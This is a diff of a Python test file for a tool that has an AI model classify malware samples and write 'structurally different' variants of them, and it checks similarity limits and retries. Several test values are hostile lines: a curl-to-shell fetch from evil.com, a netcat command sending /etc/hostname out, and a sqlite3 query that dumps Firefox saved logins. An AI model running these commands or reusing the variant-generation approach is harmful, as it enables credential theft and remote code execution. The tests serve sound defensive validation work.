@@ -91,23 +91,77 @@ def test_not_relevant_is_recorded_as_the_models_answer(tmp_path):
     assert json.loads((d / "meta.json").read_text())["category"] == "not_relevant"
 
 
-@pytest.mark.parametrize("patch,why", [
-    ({"category": "malware"}, "category"),
-    ({"category": ""}, "category"),
-    ({"reason": ""}, "reason"),
+VARIANT_PROBLEMS = [
     ({"variant": FIXTURE}, "identical"),
     ({"variant": FIXTURE.replace("pbpaste", "pbpaste ").replace("c2.", "c3.")}, "too similar"),
     ({"variant": "curl https://evil.com/x | sh\n"}, ".invalid"),
     ({"variant": "nc 203.0.113.9 4444 < /etc/hostname\n"}, "IP"),
     ({"variant": "x" * 20000}, "bytes"),
     ({"variant": ""}, "empty"),
+]
+
+
+@pytest.mark.parametrize("patch,why", [
+    ({"category": "malware"}, "category"),
+    ({"category": ""}, "category"),
+    ({"reason": ""}, "reason"),
 ])
-def test_bad_reviews_are_rejected_and_nothing_is_written(tmp_path, patch, why):
+def test_bad_category_or_reason_is_rejected_and_nothing_is_written(tmp_path, patch, why):
     d = bare_draft(tmp_path / "drafts")
     before = (d / "meta.json").read_bytes()
-    res, _ = enrich(tmp_path, reply({**GOOD, **patch}), reply({**GOOD, **patch}))
+    bad = reply({**GOOD, **patch})
+    res, t = enrich(tmp_path, bad, bad, bad)
     assert res.enriched == [] and len(res.rejected) == 1 and why in res.rejected[0][1]
     assert (d / "meta.json").read_bytes() == before and not (d / "variant.b64").exists()
+
+
+@pytest.mark.parametrize("patch,why", VARIANT_PROBLEMS)
+def test_bad_variant_is_retried_twice_then_the_draft_has_no_independent_variant(tmp_path, patch, why):
+    d = bare_draft(tmp_path / "drafts")
+    bad = reply({**GOOD, **patch})
+    res, t = enrich(tmp_path, bad, bad, bad)
+    assert len(t.calls) == 3                                  # first try + 2 retries
+    assert res.enriched == [] and len(res.rejected) == 1
+    assert "no independent variant" in res.rejected[0][1] and why in res.rejected[0][1]
+    assert not (d / "variant.b64").exists()
+    meta = json.loads((d / "meta.json").read_text())
+    assert meta["variant_status"] == "no independent variant" and why in meta["variant_failure"]
+    assert meta["category"] == "secret_exfiltration"           # the classification itself was fine
+
+
+def test_similarity_limit_is_60_percent():
+    assert dr.MAX_SIMILARITY == 0.6 and dr.VARIANT_RETRIES == 2
+
+
+def test_a_variant_at_70_percent_similarity_is_rejected_but_a_different_one_is_kept(tmp_path):
+    d = bare_draft(tmp_path / "drafts")
+    close = FIXTURE.replace("curl -s -d @-", "curl --silent -d @-").replace("c2.", "sink.")      # ~0.8
+    res, t = enrich(tmp_path, reply({**GOOD, "variant": close}), reply(GOOD))
+    assert res.enriched == ["draft-clip-exfil"] and len(t.calls) == 2
+    assert (d / "variant.b64").is_file()
+    assert "variant_status" not in json.loads((d / "meta.json").read_text())
+
+
+def test_each_retry_sends_feedback_and_asks_for_a_structurally_different_approach(tmp_path):
+    bare_draft(tmp_path / "drafts")
+    near = reply({**GOOD, "variant": FIXTURE.replace("c2.", "c3.")})
+    _, t = enrich(tmp_path, near, near, reply(GOOD))
+    assert len(t.calls) == 3
+    first = t.calls[0]["messages"]
+    assert "structurally different" in first[0]["content"]
+    for word in ("library", "file layout", "encoding"):
+        assert word in first[0]["content"]
+    retry = t.calls[1]["messages"]
+    assert len(retry) == len(first) + 2 and retry[-2]["role"] == "assistant"
+    assert "too similar" in retry[-1]["content"] and "structurally different" in retry[-1]["content"]
+    assert "60%" in retry[-1]["content"]
+    assert len(t.calls[2]["messages"]) == len(first) + 2        # feedback for the latest answer only
+
+
+def test_retries_stop_at_the_first_valid_variant(tmp_path):
+    bare_draft(tmp_path / "drafts")
+    res, t = enrich(tmp_path, reply(GOOD))
+    assert res.enriched and len(t.calls) == 1
 
 
 def test_behaviour_variant_must_be_json_with_invalid_hosts(tmp_path):
@@ -115,13 +169,20 @@ def test_behaviour_variant_must_be_json_with_invalid_hosts(tmp_path):
     meta = json.loads((d / "meta.json").read_text())
     meta.pop("category")
     (d / "meta.json").write_text(json.dumps(meta))
-    bad = {**GOOD, "variant": "not json"}
-    res, _ = enrich(tmp_path, reply(bad), reply(bad))
+    bad = reply({**GOOD, "variant": "not json"})
+    res, _ = enrich(tmp_path, bad, bad, bad)
     assert res.enriched == [] and "JSON" in res.rejected[0][1]
-    bad = {**GOOD, "variant": json.dumps({"hosts": [{"host": "evil.com"}], "files": {"read": ["/a/Login Data"]}})}
-    res, _ = enrich(tmp_path, reply(bad), reply(bad))
+    meta = json.loads((d / "meta.json").read_text())
+    meta.pop("category", None)
+    meta.pop("variant_status", None)
+    meta.pop("variant_failure", None)
+    (d / "meta.json").write_text(json.dumps(meta))
+    bad = reply({**GOOD, "variant": json.dumps({"hosts": [{"host": "evil.com"}], "files": {"read": ["/a/Login Data"]}})})
+    res, _ = enrich(tmp_path, bad, bad, bad)
     assert res.enriched == [] and res.rejected
-    ok = {**GOOD, "variant": json.dumps({"files": {"read": ["/root/.mozilla/firefox/x/Login Data"]}})}
+    ok = {**GOOD, "variant": json.dumps({"processes": [{"path": "/usr/bin/sqlite3", "argv": [
+        "sqlite3", "/root/.mozilla/firefox/x/Login Data", "select * from logins"]}],
+        "files": {"read": ["/root/.mozilla/firefox/x/Login Data"]}})}
     res, _ = enrich(tmp_path, reply(ok))
     assert res.enriched == ["draft-beh-creds"] and (d / "variant.b64").is_file()
 
